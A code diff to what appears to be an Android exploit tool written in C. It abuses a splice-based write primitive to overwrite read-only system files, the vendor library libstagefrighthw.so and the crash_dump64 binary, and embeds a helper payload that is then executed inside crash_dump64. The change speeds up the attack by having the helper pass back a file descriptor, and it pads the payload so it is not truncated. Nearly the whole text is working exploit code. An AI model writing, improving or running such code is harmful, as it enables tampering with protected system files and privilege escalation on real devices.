@@ -81,6 +81,8 @@ static void reportfmt(struct Reporter *reporter, const char *fmt, ...) {
     report(reporter, buf);
 }
 
+#include "dfr_scm.h"
+
 static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
 
 static const char *target_lib_path = "/vendor/lib64/libstagefrighthw.so";
@@ -569,10 +571,105 @@ static int do_one_write(const struct WriteChannel *ch, int file_fd, off_t offset
     return ret;
 }
 
+/*
+ * Ask the helper, ONCE, to open the vendor file and hand the descriptor back.
+ *
+ * This replaces 1 648 clone+execl+waitpid round trips with one. See dfr_scm.h
+ * for the measurement that justified it (827 ms cool, 1 893 ms hot) and for why
+ * the descriptor is passed rather than the splices batched - the short version
+ * is that batching would have moved the exploit primitive into freestanding
+ * code nothing can execute offline, and this moves nothing.
+ *
+ * `target_lib_path` and not the caller's `path` on purpose: the only
+ * use_helper call passes the literal "[vendorfile]" as a label, because the
+ * helper has always opened the global itself. Taking `path` here would quietly
+ * change which file is opened the first time those two differ.
+ *
+ * Returns a descriptor, or -1 to mean "use the per-write exec". Every failure
+ * is that, never a refusal: the fallback is the proven path, the bytes written
+ * are identical either way, and `fd use` between crash_dump64 and this domain
+ * is not knowable from here (AGENTS.md 2 - this decides a cost, not a
+ * permission).
+ */
+static int helper_open_target(struct Reporter *reporter) {
+    int sv[2];
+    if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) < 0) {
+        PLOGE("socketpair for fd mode");
+        return -1;
+    }
+    int pid = syscall(__NR_clone, SIGCHLD | CLONE_VFORK | CLONE_VM, 0, 0, 0, 0);
+    if (pid < 0) {
+        PLOGE("clone for fd mode");
+        close(sv[0]);
+        close(sv[1]);
+        return -1;
+    } else if (pid == 0) {
+        /* CLONE_VM shares memory, not the descriptor table, so this close is
+         * the child's own. CLONE_VFORK keeps the parent suspended until the
+         * exec, which is what makes using its stack here safe - the same
+         * pattern the per-write path has always used. */
+        close(sv[0]);
+        if (sv[1] != 1 && dup2(sv[1], 1) < 0) {
+            _exit(1);
+        }
+        execl(kCrashDump, "crashdump64", "fd", target_lib_path, NULL);
+        _exit(1);
+    }
+    close(sv[1]);
+    int status = 0;
+    TEMP_FAILURE_RETRY(waitpid(pid, &status, 0));
+
+    struct dfr_msghdr msg;
+    struct dfr_iovec iov;
+    __attribute__((aligned(8))) char cbuf[DFR_CMSG_SPACE];
+    char byte = 0;
+    memset(cbuf, 0, sizeof(cbuf));
+    memset(&msg, 0, sizeof(msg));
+    iov.iov_base = &byte;
+    iov.iov_len = 1;
+    msg.msg_iov = &iov;
+    msg.msg_iovlen = 1;
+    msg.msg_control = cbuf;
+    msg.msg_controllen = DFR_CMSG_SPACE;
+
+    long r = syscall(__NR_recvmsg, sv[0], &msg, 0);
+    int fd = -1;
+    if (r == 1) {
+        /* The descriptor arriving is the evidence, not the exit status: a
+         * helper that sent and then exited oddly still handed over a working
+         * descriptor, and one that exited 0 having sent nothing did not. */
+        fd = dfr_scm_extract(cbuf, msg.msg_controllen);
+    }
+    if (fd < 0) {
+        LOGW("fd mode got no descriptor: recvmsg=%ld status=%x controllen=%lu",
+             r, status, (unsigned long) msg.msg_controllen);
+    }
+    close(sv[0]);
+    return fd;
+}
+
 static int patch_file(const char *path, char *addr, size_t len, size_t foff, int beginspi, int use_helper, struct Reporter *reporter) {
     int file_fd;
+    /*
+     * The loop's own notion of whether it must exec, which is NOT the caller's
+     * any more: a patch asked for with use_helper=1 runs the ordinary splice
+     * path once the helper has handed a descriptor over. Kept as a separate
+     * variable so the fallback is byte-for-byte the old behaviour rather than a
+     * reinterpretation of the parameter.
+     */
+    int loop_helper = use_helper;
+    unsigned long long helper_open_ns = 0;
     if (use_helper) {
-        file_fd = -1;
+        const unsigned long long t_open = dfr_now_ns();
+        file_fd = helper_open_target(reporter);
+        helper_open_ns = 0;
+        dfr_add_span(&helper_open_ns, t_open, dfr_now_ns());
+        if (file_fd >= 0) {
+            loop_helper = 0;
+            REPORTLN("HF fd=1");
+        } else {
+            REPORTLN("HF fd=0");
+        }
     } else {
         file_fd = open(path, O_RDONLY);
         if (file_fd < 0) {
@@ -602,6 +699,9 @@ static int patch_file(const char *path, char *addr, size_t len, size_t foff, int
     //REPORTLN("patch at offset %zu", foff);
 
     struct WriteCost cost = {0, 0, 0, 0};
+    /* The one exec is still helper time, so WC h_us stays comparable with the
+     * boots that paid it 1 648 times. */
+    cost.helper_ns = helper_open_ns;
     /*
      * Opened once, here, and still counted as setup so the WRITECOST report
      * stays comparable with the boots that paid it per write: `s_us` is the
@@ -619,7 +719,7 @@ static int patch_file(const char *path, char *addr, size_t len, size_t foff, int
     for (int i = 0; i < len / 4; i++) {
         uint32_t spi = beginspi + i;
         off_t off = foff + i * 4;
-        if (do_one_write(&ch, file_fd, off, spi, use_helper, &cost) < 0) {
+        if (do_one_write(&ch, file_fd, off, spi, loop_helper, &cost) < 0) {
             LOGW("do_one_write #%d at off=0x%lx failed", i, (long) off);
             /* The channel goes with the failure: its pipe may hold a partial
              * drain, and nothing may write on it again (struct WriteChannel). */
@@ -667,7 +767,7 @@ static int patch_file(const char *path, char *addr, size_t len, size_t foff, int
     if (cost.n > 0) {
         unsigned long long rest = cost.total_ns > cost.setup_ns + cost.helper_ns
                 ? cost.total_ns - cost.setup_ns - cost.helper_ns : 0;
-        REPORTLN("WC n=%u h=%u", cost.n, (unsigned) !!use_helper);
+        REPORTLN("WC n=%u h=%u", cost.n, (unsigned) !!loop_helper);
         REPORTLN("WC t_us=%llu", cost.total_ns / 1000);
         REPORTLN("WC s_us=%llu", cost.setup_ns / 1000);
         REPORTLN("WC h_us=%llu", cost.helper_ns / 1000);
@@ -936,6 +1036,11 @@ asm(
     ".global splice_helper_end\n"
     "splice_helper_start:\n"
     ".incbin \"splicehelper\"\n"
+    /* patch_file writes len/4 words, so a payload whose size is not a multiple
+     * of four would have its last bytes silently dropped - a truncated helper
+     * written into crash_dump64 and executed there. 832 bytes happened to be
+     * aligned; nothing guaranteed it, and this change grows the file. */
+    ".balign 4\n"
     "splice_helper_end:\n"
     );
 
